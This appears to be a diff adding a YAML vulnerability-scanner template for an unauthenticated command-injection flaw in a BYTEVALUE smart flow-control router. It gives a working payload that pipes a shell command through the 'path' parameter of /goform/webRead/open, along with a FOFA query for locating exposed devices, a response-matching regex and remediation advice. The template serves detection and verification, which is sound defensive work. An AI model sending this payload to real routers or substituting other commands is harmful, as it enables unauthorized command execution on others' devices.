@@ -1,0 +1,70 @@
+Id:
+VulnIde: 'vuln-Tss-0672'
+Name: 'B7-1百为-智能流控路由器-RCE'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: '/goform/webRead/open/?path=|whoami'
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: regex
+    ResponseIndex: -1
+    Target: body
+    Condition: match
+    Content: '(?i)(^|[^a-z0-9_:\\])(nt authority\\(?:system|local service|network service)|[a-z][a-z0-9_.-]{1,31}\\(?:administrator|admin|system|user|root|guest|www-data|nobody))( |$|[^a-z0-9_.\\-])'
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】B7-1百为-智能流控路由器-RCE
+
+  漏洞描述：
+
+  百为智能流控路由器 /goform/webRead/open 路由的 ?path 参数存在有回显的
+  命令注入漏洞
+  ,未经身份认证的攻击者可以利用此漏洞执行任意指令，获取服务器权限。
+
+  # 网站图片:
+
+  网络测绘:
+
+  # fofa语法：
+
+  FOFA：app="BYTEVALUE-智能流控路由器"
+
+  漏洞复现:
+
+  payload：
+
+  GET /goform/webRead/open/?path=|whoami HTTP/1.1
+  Host: your-ip
+  Accept-Encoding: gzip
+  User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_14_3) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/12.0.3 Safari/605.1.15
+
+  效果图:
+
+  修复建议:
+
+  目前官方已提供解决方案，请关注厂商主页更新：http://www.bytevalue.com/
+
+  通过防火墙等安全设备设置访问策略，设置白名单访问。
+
+  如非必要，禁止公网访问该系统。
+  【判定依据】响应体出现 `whoami` 输出（Windows 账户名）——命令执行结果回显，是硬证据。
+  【已知边界】回显特征较短，若页面本身含相同字样可能误报（请人工复核命中证据）；无回显的目标应改用反连（oob）类模版。
+  【语料来源】xsssql（xsssql/aid-16764）
+Solution: |-
+  禁止把用户输入拼接进命令执行函数（`system/exec/ProcessBuilder`）；使用参数数组形式调用、对输入做白名单校验；Web 进程降权运行。
+AddTime: 2026-09-20T00:00:00+08:00
+References: 'http://www.bytevalue.com/'
+PocType: yaml
+PocNum: 1
+Hash: ""
